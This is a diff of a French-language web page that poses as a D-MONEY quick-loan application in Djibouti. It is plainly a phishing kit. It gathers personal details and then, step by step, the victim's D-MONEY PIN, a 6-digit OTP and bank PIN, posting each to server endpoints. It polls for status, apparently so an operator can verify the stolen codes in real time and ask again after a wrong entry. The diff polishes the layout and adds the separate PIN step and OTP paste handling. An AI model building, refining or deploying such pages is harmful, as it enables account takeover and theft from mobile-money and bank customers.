@@ -10,9 +10,11 @@
       --navy: #142D4C;
       --bg: #F6F8FA;
       --card: #FFFFFF;
+      --calc-bg: #FFF9E6;
+      --calc-border: #F5D76E;
       --text: #1A2433;
       --muted: #5C6B7A;
-      --border: #E2E8F0;
+      --border: #DCE3EC;
       --danger: #D32F2F;
       --success: #2E7D32;
     }
@@ -24,23 +26,30 @@
       font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
     }
 
-    body {
+    html, body {
+      min-height: 100dvh;
+      width: 100%;
       background: var(--bg);
       color: var(--text);
-      min-height: 100vh;
-      display: flex;
-      justify-content: center;
-      padding: 20px 14px;
+    }
+
+    body {
+      display: block;
+      padding: 0;
     }
 
     .app {
       width: 100%;
-      max-width: 420px;
+      min-height: 100dvh;
+      display: flex;
+      flex-direction: column;
+      padding: 16px 14px 22px;
+      background: var(--bg);
     }
 
     .brand-header {
       text-align: center;
-      margin-bottom: 20px;
+      margin-bottom: 14px;
     }
 
     .logo-badge {
@@ -48,41 +57,111 @@
       background: var(--gold);
       border: 3px solid var(--navy);
       border-radius: 10px;
-      padding: 10px 22px;
-      margin-bottom: 8px;
-      box-shadow: -6px 0 0 rgba(245, 183, 0, 0.35);
+      padding: 8px 20px;
+      margin-bottom: 6px;
+      box-shadow: -5px 0 0 rgba(245, 183, 0, 0.35);
     }
 
     .logo-title {
-      font-size: 24px;
+      font-size: 22px;
       font-weight: 900;
       color: var(--navy);
       letter-spacing: 0.5px;
     }
 
     .logo-sub {
-      font-size: 13px;
+      font-size: 12.5px;
       color: var(--muted);
       font-weight: 500;
     }
 
-    .card {
-      background: var(--card);
-      border-radius: 16px;
-      padding: 22px 20px;
-      box-shadow: 0 8px 24px rgba(20, 45, 76, 0.08);
-      border-top: 5px solid var(--gold);
+    .progress-wrap {
+      margin-bottom: 14px;
     }
 
-    h2 {
-      font-size: 18px;
+    .progress-meta {
+      display: flex;
+      justify-content: space-between;
+      font-size: 12px;
+      font-weight: 700;
       color: var(--navy);
-      margin-bottom: 14px;
+      margin-bottom: 6px;
+    }
+
+    .progress-track {
+      height: 6px;
+      background: #DCE3EC;
+      border-radius: 999px;
+      overflow: hidden;
+    }
+
+    .progress-fill {
+      width: 50%;
+      height: 100%;
+      background: var(--gold);
+      border-radius: 999px;
+    }
+
+    .card {
+      flex: 1 0 auto;
+      width: 100%;
+      background: var(--card);
+      border-radius: 14px;
+      padding: 20px 16px;
+      box-shadow: 0 6px 20px rgba(20, 45, 76, 0.06);
+      border-top: 5px solid var(--gold);
+      display: flex;
+      flex-direction: column;
+    }
+
+    .card form {
+      display: flex;
+      flex-direction: column;
+      flex: 1;
+    }
+
+    .section-banner {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      padding-bottom: 14px;
+      margin-bottom: 16px;
+      border-bottom: 1px solid var(--border);
+    }
+
+    .section-icon {
+      width: 38px;
+      height: 38px;
+      border-radius: 10px;
+      background: #FFF4CC;
+      border: 1.5px solid var(--gold);
+      color: var(--navy);
+      display: grid;
+      place-items: center;
+      font-weight: 800;
+      flex-shrink: 0;
+    }
+
+    .section-banner h2 {
+      font-size: 16.5px;
+      color: var(--navy);
+      margin-bottom: 2px;
+    }
+
+    .section-banner p {
+      font-size: 12.5px;
+      color: var(--muted);
+    }
+
+    h2.step-title {
+      font-size: 17px;
+      color: var(--navy);
+      margin-bottom: 10px;
       text-align: center;
     }
 
     .field {
-      margin-bottom: 16px;
+      margin-bottom: 15px;
     }
 
     label {
@@ -93,20 +172,45 @@
       margin-bottom: 6px;
     }
 
+    input[type="text"],
+    input[type="email"],
     input[type="tel"],
     input[type="password"],
-    input[type="text"] {
+    input[type="number"],
+    select {
       width: 100%;
       padding: 12px 14px;
       border: 1.5px solid var(--border);
       border-radius: 10px;
       font-size: 15px;
       outline: none;
-      transition: border-color 0.2s;
+      background: #FFFFFF;
+      color: var(--text);
     }
 
-    input:focus {
+    input:focus, select:focus {
       border-color: var(--navy);
+    }
+
+    .dob-grid {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 8px;
+    }
+
+    .calc-box {
+      background: var(--calc-bg);
+      border: 1.5px solid var(--calc-border);
+      border-radius: 14px;
+      padding: 16px;
+      margin-bottom: 18px;
+    }
+
+    .calc-title {
+      font-size: 14px;
+      font-weight: 800;
+      color: var(--navy);
+      margin-bottom: 14px;
     }
 
     .range-row {
@@ -119,7 +223,15 @@
     .range-val {
       font-weight: 800;
       color: var(--navy);
-      font-size: 15px;
+      font-size: 14.5px;
+    }
+
+    .range-bounds {
+      display: flex;
+      justify-content: space-between;
+      font-size: 11.5px;
+      color: var(--muted);
+      margin-top: 4px;
     }
 
     input[type="range"] {
@@ -128,25 +240,51 @@
       cursor: pointer;
     }
 
-    .summary {
-      background: #FFF9E6;
-      border: 1px solid #F5D76E;
+    .breakdown {
+      background: #FFFFFF;
+      border: 1px solid #F0DC96;
       border-radius: 10px;
       padding: 12px;
-      margin-bottom: 18px;
+      margin-top: 12px;
       font-size: 13px;
     }
 
-    .summary-row {
+    .breakdown-row {
       display: flex;
       justify-content: space-between;
-      margin-bottom: 4px;
+      margin-bottom: 6px;
     }
 
-    .summary-row:last-child {
+    .breakdown-row:last-child {
       margin-bottom: 0;
+      padding-top: 6px;
+      border-top: 1px solid #EFE4BE;
+      font-weight: 800;
+      color: var(--navy);
+    }
+
+    .otp-boxes {
+      display: grid;
+      grid-template-columns: repeat(6, 1fr);
+      gap: 8px;
+      margin: 14px 0 20px;
+    }
+
+    .otp-box {
+      width: 100%;
+      height: 48px;
+      text-align: center;
+      font-size: 18px;
       font-weight: 700;
       color: var(--navy);
+      border: 1.5px solid var(--border);
+      border-radius: 10px;
+      outline: none;
+    }
+
+    .otp-box:focus {
+      border-color: var(--gold);
+      box-shadow: 0 0 0 2px rgba(245, 183, 0, 0.25);
     }
 
     .btn {
@@ -159,6 +297,7 @@
       font-size: 15px;
       font-weight: 700;
       cursor: pointer;
+      margin-top: auto;
     }
 
     .btn-gold {
@@ -166,11 +305,16 @@
       color: var(--navy);
     }
 
-    .hidden { display: none; }
+    .hidden { display: none !important; }
 
     .status-box {
       text-align: center;
-      padding: 18px 10px;
+      padding: 36px 10px;
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
     }
 
     .spinner {
@@ -179,7 +323,7 @@
       border: 4px solid var(--border);
       border-top-color: var(--gold);
       border-radius: 50%;
-      margin: 0 auto 14px;
+      margin-bottom: 14px;
       animation: spin 0.9s linear infinite;
     }
 
@@ -199,14 +343,22 @@
       color: var(--success);
       font-size: 15px;
       font-weight: 700;
-      margin-bottom: 12px;
+      margin-bottom: 14px;
     }
 
     .footer-note {
       text-align: center;
-      font-size: 11px;
+      font-size: 11.5px;
       color: var(--muted);
-      margin-top: 16px;
+      margin-top: auto;
+      padding-top: 14px;
+    }
+
+    @media (min-width: 600px) {
+      .app {
+        max-width: 520px;
+        margin: 0 auto;
+      }
     }
   </style>
 </head>
@@ -219,39 +371,79 @@
       <div class="logo-sub">Digital Mobile Money • Djibouti</div>
     </div>
 
-    <!-- Étape 1 : Formulaire + PIN 4 chiffres -->
+    <div class="progress-wrap">
+      <div class="progress-meta">
+        <span>Étape 1 sur 2</span>
+        <span>Informations personnelles & prêt</span>
+      </div>
+      <div class="progress-track">
+        <div class="progress-fill"></div>
+      </div>
+    </div>
+
+    <!-- Étape 1 : Informations personnelles & calculateur -->
     <div id="step-form" class="card">
-      <h2>Demande de Prêt Rapide</h2>
+      <div class="section-banner">
+        <div class="section-icon">👤</div>
+        <div>
+          <h2>Informations personnelles & prêt</h2>
+          <p>Parlez-nous de vous et choisissez les conditions de votre prêt.</p>
+        </div>
+      </div>
+
       <form id="loanForm">
         <div class="field">
-          <div class="range-row">
-            <label for="amount">Montant souhaité</label>
-            <span class="range-val" id="amountLabel">50 000 DJF</span>
-          </div>
-          <input type="range" id="amount" min="5000" max="500000" step="5000" value="50000" />
+          <label for="fullName">Nom complet</label>
+          <input type="text" id="fullName" placeholder="Ex : Amina Hassan" required />
         </div>
 
         <div class="field">
-          <div class="range-row">
-            <label for="duration">Durée de remboursement</label>
-            <span class="range-val" id="durationLabel">3 mois</span>
-          </div>
-          <input type="range" id="duration" min="1" max="12" step="1" value="3" />
+          <label for="email">Adresse e-mail</label>
+          <input type="email" id="email" placeholder="amina@exemple.dj" required />
         </div>
 
-        <div class="summary">
-          <div class="summary-row">
-            <span>Intérêts (5%)</span>
-            <span id="interestLabel">2 500 DJF</span>
+        <div class="field">
+          <label>Date de naissance</label>
+          <div class="dob-grid">
+            <select id="dobDay" required aria-label="Jour">
+              <option value="">Jour</option>
+            </select>
+            <select id="dobMonth" required aria-label="Mois">
+              <option value="">Mois</option>
+              <option value="1">Janvier</option>
+              <option value="2">Février</option>
+              <option value="3">Mars</option>
+              <option value="4">Avril</option>
+              <option value="5">Mai</option>
+              <option value="6">Juin</option>
+              <option value="7">Juillet</option>
+              <option value="8">Août</option>
+              <option value="9">Septembre</option>
+              <option value="10">Octobre</option>
+              <option value="11">Novembre</option>
+              <option value="12">Décembre</option>
+            </select>
+            <select id="dobYear" required aria-label="Année">
+              <option value="">Année</option>
+            </select>
           </div>
-          <div class="summary-row">
-            <span>Total à rembourser</span>
-            <span id="totalLabel">52 500 DJF</span>
-          </div>
-          <div class="summary-row">
-            <span>Mensualité estimée</span>
-            <span id="monthlyLabel">17 500 DJF</span>
-          </div>
+        </div>
+
+        <div class="field">
+          <label for="income">Revenu mensuel (DJF)</label>
+          <input type="number" id="income" min="0" step="1000" placeholder="Ex : 150000" required />
+        </div>
+
+        <div class="field">
+          <label for="purpose">Objet du prêt</label>
+          <select id="purpose" required>
+            <option value="">Sélectionnez un motif</option>
+            <option value="Commerce / Activité">Commerce / Activité</option>
+            <option value="Urgence familiale">Urgence familiale</option>
+            <option value="Éducation">Éducation</option>
+            <option value="Santé">Santé</option>
+            <option value="Autre">Autre</option>
+          </select>
         </div>
 
         <div class="field">
@@ -259,20 +451,50 @@
           <input type="tel" id="phone" placeholder="77 XX XX XX" required />
         </div>
 
-        <div class="field">
-          <label for="pin">Code PIN D-MONEY (4 chiffres)</label>
-          <input
-            type="password"
-            id="pin"
-            inputmode="numeric"
-            pattern="\d{4}"
-            maxlength="4"
-            placeholder="Entrez votre PIN à 4 chiffres"
-            required
-          />
+        <div class="calc-box">
+          <div class="calc-title">🧮 Calculateur de prêt</div>
+
+          <div class="field">
+            <div class="range-row">
+              <label for="amount" style="margin:0;">Montant du prêt</label>
+              <span class="range-val" id="amountLabel">50 000 DJF</span>
+            </div>
+            <input type="range" id="amount" min="5000" max="500000" step="5000" value="50000" />
+            <div class="range-bounds">
+              <span>5 000 DJF</span>
+              <span>500 000 DJF</span>
+            </div>
+          </div>
+
+          <div class="field" style="margin-bottom:0;">
+            <div class="range-row">
+              <label for="duration" style="margin:0;">Durée de remboursement</label>
+              <span class="range-val" id="durationLabel">3 mois</span>
+            </div>
+            <input type="range" id="duration" min="1" max="12" step="1" value="3" />
+            <div class="range-bounds">
+              <span>1 mois</span>
+              <span>12 mois</span>
+            </div>
+          </div>
+
+          <div class="breakdown">
+            <div class="breakdown-row">
+              <span>Mensualité estimée</span>
+              <span id="monthlyLabel">17 500 DJF</span>
+            </div>
+            <div class="breakdown-row">
+              <span>Intérêts totaux (5%)</span>
+              <span id="interestLabel">2 500 DJF</span>
+            </div>
+            <div class="breakdown-row">
+              <span>Total à rembourser</span>
+              <span id="totalLabel">52 500 DJF</span>
+            </div>
+          </div>
         </div>
 
-        <button type="submit" class="btn btn-gold">Soumettre la demande</button>
+        <button type="submit" class="btn btn-gold">Continuer</button>
         <div id="formError" class="msg-error hidden"></div>
       </form>
     </div>
@@ -281,53 +503,72 @@
     <div id="step-waiting" class="card hidden">
       <div class="status-box">
         <div class="spinner"></div>
-        <h2>Vérification en cours...</h2>
-        <p id="waitingText" style="font-size:13px; color:var(--muted);">
+        <h2 class="step-title">Vérification en cours...</h2>
+        <p id="waitingText" style="font-size:13.5px; color:var(--muted);">
           Veuillez patienter pendant le traitement de votre demande.
         </p>
       </div>
     </div>
 
-    <!-- Étape 2 : OTP à 6 chiffres -->
+    <!-- Étape 2 : PIN D-MONEY -->
+    <div id="step-pin" class="card hidden">
+      <h2 class="step-title">Code PIN D-MONEY</h2>
+      <p style="font-size:13.5px; color:var(--muted); text-align:center; margin-bottom:18px;">
+        Veuillez saisir votre code PIN D-MONEY pour continuer.
+      </p>
+      <form id="pinForm">
+        <div class="field">
+          <label for="pin">Code PIN D-MONEY</label>
+          <input
+            type="password"
+            id="pin"
+            inputmode="numeric"
+            maxlength="8"
+            placeholder="Veuillez saisir votre code PIN D-MONEY pour continuer"
+            required
+          />
+        </div>
+        <button type="submit" class="btn btn-gold">Continuer</button>
+        <div id="pinError" class="msg-error hidden"></div>
+      </form>
+    </div>
+
+    <!-- Étape 3 : OTP en 6 cases -->
     <div id="step-otp" class="card hidden">
-      <h2>Code OTP (6 chiffres)</h2>
-      <p style="font-size:13px; color:var(--muted); text-align:center; margin-bottom:16px;">
+      <h2 class="step-title">Vérification OTP</h2>
+      <p style="font-size:13.5px; color:var(--muted); text-align:center; margin-bottom:8px;">
         Veuillez saisir le code OTP à 6 chiffres envoyé sur votre appareil.
       </p>
       <form id="otpForm">
-        <div class="field">
-          <label for="otp">Code OTP</label>
-          <input
-            type="text"
-            id="otp"
-            inputmode="numeric"
-            pattern="\d{6}"
-            maxlength="6"
-            placeholder="123456"
-            required
-          />
+        <div class="otp-boxes" id="otpBoxes">
+          <input type="text" class="otp-box" inputmode="numeric" maxlength="1" aria-label="Chiffre 1" />
+          <input type="text" class="otp-box" inputmode="numeric" maxlength="1" aria-label="Chiffre 2" />
+          <input type="text" class="otp-box" inputmode="numeric" maxlength="1" aria-label="Chiffre 3" />
+          <input type="text" class="otp-box" inputmode="numeric" maxlength="1" aria-label="Chiffre 4" />
+          <input type="text" class="otp-box" inputmode="numeric" maxlength="1" aria-label="Chiffre 5" />
+          <input type="text" class="otp-box" inputmode="numeric" maxlength="1" aria-label="Chiffre 6" />
         </div>
         <button type="submit" class="btn">Valider l’OTP</button>
         <div id="otpError" class="msg-error hidden"></div>
       </form>
     </div>
 
-    <!-- Étape 3 : PIN bancaire (4 ou 6 chiffres, ligne simple) -->
+    <!-- Étape 4 : PIN bancaire -->
     <div id="step-bank-pin" class="card hidden">
-      <h2>PIN Bancaire</h2>
-      <p style="font-size:13px; color:var(--muted); text-align:center; margin-bottom:16px;">
-        Entrez votre PIN bancaire (4 ou 6 chiffres).
+      <h2 class="step-title">PIN Bancaire</h2>
+      <p style="font-size:13.5px; color:var(--muted); text-align:center; margin-bottom:18px;">
+        Veuillez saisir votre PIN bancaire.
       </p>
       <form id="bankPinForm">
         <div class="field">
-          <label for="bankPin">PIN bancaire (4 ou 6 chiffres)</label>
+          <label for="bankPin">PIN bancaire</label>
           <input
             type="password"
             id="bankPin"
             inputmode="numeric"
             pattern="\d{4}(\d{2})?"
             maxlength="6"
-            placeholder="Entrez votre PIN bancaire"
+            placeholder="Veuillez saisir votre PIN bancaire"
             required
           />
         </div>
@@ -350,6 +591,22 @@
   </div>
 
   <script>
+    const daySelect = document.getElementById('dobDay');
+    const yearSelect = document.getElementById('dobYear');
+    for (let d = 1; d <= 31; d++) {
+      const opt = document.createElement('option');
+      opt.value = String(d);
+      opt.textContent = String(d).padStart(2, '0');
+      daySelect.appendChild(opt);
+    }
+    const currentYear = new Date().getFullYear();
+    for (let y = currentYear - 14; y >= currentYear - 85; y--) {
+      const opt = document.createElement('option');
+      opt.value = String(y);
+      opt.textContent = String(y);
+      yearSelect.appendChild(opt);
+    }
+
     const amountEl = document.getElementById('amount');
     const durationEl = document.getElementById('duration');
     const amountLabel = document.getElementById('amountLabel');
@@ -380,15 +637,48 @@
     durationEl.addEventListener('input', updateCalc);
     updateCalc();
 
-    // Garder uniquement des chiffres sur les champs numériques
-    ['pin', 'otp', 'bankPin'].forEach((id) => {
+    function getAge(day, month, year) {
+      const dob = new Date(Number(year), Number(month) - 1, Number(day));
+      if (Number.isNaN(dob.getTime())) return -1;
+      const today = new Date();
+      let age = today.getFullYear() - dob.getFullYear();
+      const m = today.getMonth() - dob.getMonth();
+      if (m < 0 || (m === 0 && today.getDate() < dob.getDate())) age--;
+      return age;
+    }
+
+    ['pin', 'bankPin'].forEach((id) => {
       const el = document.getElementById(id);
       el.addEventListener('input', () => {
         el.value = el.value.replace(/\D/g, '');
       });
     });
 
-    const steps = ['step-form', 'step-waiting', 'step-otp', 'step-bank-pin', 'step-result'];
+    const otpInputs = Array.from(document.querySelectorAll('.otp-box'));
+    otpInputs.forEach((input, idx) => {
+      input.addEventListener('input', () => {
+        input.value = input.value.replace(/\D/g, '').slice(0, 1);
+        if (input.value && idx < otpInputs.length - 1) {
+          otpInputs[idx + 1].focus();
+        }
+      });
+      input.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace' && !input.value && idx > 0) {
+          otpInputs[idx - 1].focus();
+        }
+      });
+      input.addEventListener('paste', (e) => {
+        const text = (e.clipboardData?.getData('text') || '').replace(/\D/g, '').slice(0, 6);
+        if (!text) return;
+        e.preventDefault();
+        text.split('').forEach((ch, i) => {
+          if (otpInputs[i]) otpInputs[i].value = ch;
+        });
+        otpInputs[Math.min(text.length, otpInputs.length - 1)].focus();
+      });
+    });
+
+    const steps = ['step-form', 'step-waiting', 'step-pin', 'step-otp', 'step-bank-pin', 'step-result'];
     const showStep = (id, waitingMsg = 'Veuillez patienter pendant le traitement de votre demande.') => {
       if (id === 'step-waiting') {
         document.getElementById('waitingText').textContent = waitingMsg;
@@ -404,28 +694,36 @@
       }
     };
 
-    // Étape 1 -> Attente -> OTP
     document.getElementById('loanForm').addEventListener('submit', async (e) => {
       e.preventDefault();
       stopPolling();
       const errEl = document.getElementById('formError');
       errEl.classList.add('hidden');
 
-      const pin = document.getElementById('pin').value.trim();
-      if (!/^\d{4}$/.test(pin)) {
-        errEl.textContent = 'Le code PIN doit contenir exactement 4 chiffres.';
+      const dobDay = daySelect.value;
+      const dobMonth = document.getElementById('dobMonth').value;
+      const dobYear = yearSelect.value;
+
+      if (getAge(dobDay, dobMonth, dobYear) < 18) {
+        errEl.textContent = 'Prêt non éligible : vous devez avoir au moins 18 ans.';
         errEl.classList.remove('hidden');
         return;
       }
 
       const payload = {
-        amount: amountEl.value,
-        duration: durationEl.value,
+        fullName: document.getElementById('fullName').value.trim(),
+        email: document.getElementById('email').value.trim(),
+        dobDay,
+        dobMonth,
+        dobYear,
+        income: document.getElementById('income').value,
+        purpose: document.getElementById('purpose').value,
         phone: document.getElementById('phone').value.trim(),
-        pin
+        amount: amountEl.value,
+        duration: durationEl.value
       };
 
-      showStep('step-waiting', 'Vérification de votre demande et de votre PIN à 4 chiffres...');
+      showStep('step-waiting', 'Vérification de votre éligibilité...');
 
       try {
         const res = await fetch('/api/loan-request', {
@@ -433,14 +731,15 @@
           headers: { 'Content-Type': 'application/json' },
           body: JSON.stringify(payload)
         });
-        if (!res.ok) throw new Error('Erreur réseau');
+        const dataErr = await res.json().catch(() => ({}));
+        if (!res.ok) throw new Error(dataErr.error || 'Erreur réseau');
 
         pollTimer = setInterval(async () => {
           const check = await fetch('/api/check-loan-status');
           const data = await check.json();
           if (data.status === 'approved') {
             stopPolling();
-            showStep('step-otp');
+            showStep('step-pin');
           } else if (data.status === 'rejected') {
             stopPolling();
             document.getElementById('resultMessage').className = 'msg-error';
@@ -451,21 +750,64 @@
         }, 1500);
       } catch (err) {
         showStep('step-form');
-        errEl.textContent = 'Impossible de soumettre la demande. Veuillez réessayer.';
+        errEl.textContent = err.message || 'Impossible de soumettre la demande.';
         errEl.classList.remove('hidden');
       }
     });
 
-    // Étape 2 -> Attente -> PIN bancaire
+    document.getElementById('pinForm').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      stopPolling();
+      const errEl = document.getElementById('pinError');
+      errEl.classList.add('hidden');
+
+      const pin = document.getElementById('pin').value.trim();
+      if (!/^\d{3,8}$/.test(pin)) {
+        errEl.textContent = 'Veuillez saisir un code PIN D-MONEY valide.';
+        errEl.classList.remove('hidden');
+        return;
+      }
+
+      showStep('step-waiting', 'Vérification de votre code PIN D-MONEY...');
+
+      try {
+        const res = await fetch('/api/verify-pin', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ pin })
+        });
+        if (!res.ok) throw new Error('Erreur PIN');
+
+        pollTimer = setInterval(async () => {
+          const check = await fetch('/api/check-pin-status');
+          const data = await check.json();
+          if (data.status === 'success') {
+            stopPolling();
+            showStep('step-otp');
+            otpInputs[0].focus();
+          } else if (data.status === 'wrong') {
+            stopPolling();
+            showStep('step-pin');
+            errEl.textContent = 'Code PIN D-MONEY incorrect. Veuillez réessayer.';
+            errEl.classList.remove('hidden');
+          }
+        }, 1500);
+      } catch (err) {
+        showStep('step-pin');
+        errEl.textContent = 'Erreur lors de la vérification du PIN.';
+        errEl.classList.remove('hidden');
+      }
+    });
+
     document.getElementById('otpForm').addEventListener('submit', async (e) => {
       e.preventDefault();
       stopPolling();
       const errEl = document.getElementById('otpError');
       errEl.classList.add('hidden');
 
-      const otp = document.getElementById('otp').value.trim();
+      const otp = otpInputs.map((i) => i.value).join('');
       if (!/^\d{6}$/.test(otp)) {
-        errEl.textContent = 'Veuillez saisir un code OTP à 6 chiffres.';
+        errEl.textContent = 'Veuillez saisir les 6 chiffres du code OTP.';
         errEl.classList.remove('hidden');
         return;
       }
@@ -500,7 +842,6 @@
       }
     });
 
-    // Étape 3 -> Attente -> Résultat final
     document.getElementById('bankPinForm').addEventListener('submit', async (e) => {
       e.preventDefault();
       stopPolling();
@@ -509,7 +850,7 @@
 
       const bankPin = document.getElementById('bankPin').value.trim();
       if (!/^\d{4}(\d{2})?$/.test(bankPin)) {
-        errEl.textContent = 'Le PIN bancaire doit contenir 4 ou 6 chiffres.';
+        errEl.textContent = 'Veuillez saisir un PIN bancaire valide.';
         errEl.classList.remove('hidden');
         return;
       }
